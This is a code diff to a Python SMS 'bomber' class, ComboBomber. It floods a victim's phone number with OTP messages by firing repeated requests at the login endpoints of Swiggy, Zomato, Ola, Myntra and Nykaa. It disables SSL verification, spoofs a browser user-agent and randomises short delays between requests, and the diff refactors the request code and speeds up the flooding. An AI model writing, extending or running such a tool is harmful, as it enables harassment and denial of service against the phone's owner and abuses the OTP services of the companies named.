@@ -12,7 +12,6 @@ class ComboBomber:
         self._rr = {}
 
     async def start(self):
-        # SSL false taaki free endpoints pe certificate error na aaye
         self.session = aiohttp.ClientSession(
             timeout=aiohttp.ClientTimeout(total=10),
             connector=aiohttp.TCPConnector(ssl=False),
@@ -22,70 +21,49 @@ class ComboBomber:
         if self.session:
             await self.session.close()
 
-    # ---------- FREE OTP ENDPOINTS ----------
-    
-    async def _swiggy(self, phone):
-        url = "https://www.swiggy.com/dapi/auth/sms-otp"
-        headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)", "Content-Type": "application/json"}
+    async def _request(self, name, url, payload, is_json=True):
+        headers = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "Content-Type": "application/json" if is_json else "application/x-www-form-urlencoded",
+            "Accept": "application/json, text/plain, */*"
+        }
         try:
-            async with self.session.post(url, json={"mobile": phone}, headers=headers) as r:
-                return r.status in (200, 201)
-        except Exception: return False
+            if is_json:
+                async with self.session.post(url, json=payload, headers=headers) as r:
+                    print(f"[{name}] STATUS: {r.status}")
+                    return r.status in (200, 201)
+            else:
+                async with self.session.post(url, data=payload, headers=headers) as r:
+                    print(f"[{name}] STATUS: {r.status}")
+                    return r.status == 200
+        except Exception as e:
+            print(f"[{name}] EXCEPTION: {str(e)}")
+            return False
+
+    async def _swiggy(self, phone):
+        return await self._request("swiggy", "https://www.swiggy.com/dapi/auth/sms-otp", {"mobile": phone})
 
     async def _zomato(self, phone):
-        url = "https://www.zomato.com/php/o2_api_handler.php"
-        headers = {"User-Agent": "Mozilla/5.0"}
-        data = {"action": "send_otp", "phone": phone}
-        try:
-            async with self.session.post(url, data=data, headers=headers) as r:
-                return r.status == 200
-        except Exception: return False
+        return await self._request("zomato", "https://www.zomato.com/php/o2_api_handler.php", {"action": "send_otp", "phone": phone}, is_json=False)
 
     async def _ola(self, phone):
-        url = "https://api.olacabs.com/v1/otp"
-        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
-        try:
-            async with self.session.post(url, json={"phone": phone}, headers=headers) as r:
-                return r.status in (200, 201)
-        except Exception: return False
+        return await self._request("ola", "https://api.olacabs.com/v1/otp", {"phone": phone})
 
     async def _myntra(self, phone):
-        url = "https://www.myntra.com/gateway/v2/user/otp/generate"
-        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
-        try:
-            async with self.session.post(url, json={"mobile": phone}, headers=headers) as r:
-                return r.status == 200
-        except Exception: return False
+        return await self._request("myntra", "https://www.myntra.com/gateway/v2/user/otp/generate", {"mobile": phone})
 
     async def _nykaa(self, phone):
-        url = "https://www.nykaa.com/appapi/v1/auth/send-otp"
-        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
-        try:
-            async with self.session.post(url, json={"mobile": phone, "country_code": "91"}, headers=headers) as r:
-                return r.status == 200
-        except Exception: return False
-
-    async def _uber(self, phone):
-        url = "https://auth.uber.com/v2/otp/send"
-        headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"}
-        try:
-            async with self.session.post(url, json={"phone": f"+91{phone}"}, headers=headers) as r:
-                return r.status == 200
-        except Exception: return False
-
-    # ---------------------------------------
+        return await self._request("nykaa", "https://www.nykaa.com/appapi/v1/auth/send-otp", {"mobile": phone, "country_code": "91"})
 
     async def fire_round(self, phone: str) -> dict:
         results = {"sms_ok": 0}
         
-        # Saare free endpoints ki list
         endpoints = [
             ("swiggy", self._swiggy),
             ("zomato", self._zomato),
             ("ola", self._ola),
             ("myntra", self._myntra),
             ("nykaa", self._nykaa),
-            ("uber", self._uber),
         ]
         
         random.shuffle(endpoints)
@@ -95,11 +73,9 @@ class ComboBomber:
                 ok = await fn(phone)
                 if ok: 
                     results["sms_ok"] += 1
-                    # print(f"OTP Sent via {name}") # Render logs ke liye
-            except Exception as e:
+            except Exception:
                 pass
-            # Har endpoint ke beech me chhota gap
-            await asyncio.sleep(random.uniform(0.5, 1.5))
+            await asyncio.sleep(random.uniform(0.3, 1.0))
             
         return results
 
@@ -128,7 +104,7 @@ class ComboBomber:
         final = self.jobs.pop(job_id)
         return {
             "rounds": final["rounds"], 
-            "voice_calls": 0, # Voice ab available nahi hai
+            "voice_calls": 0, 
             "sms_otps": final["sms_total"], 
             "duration_actual": int(time.time() - start_time)
         }
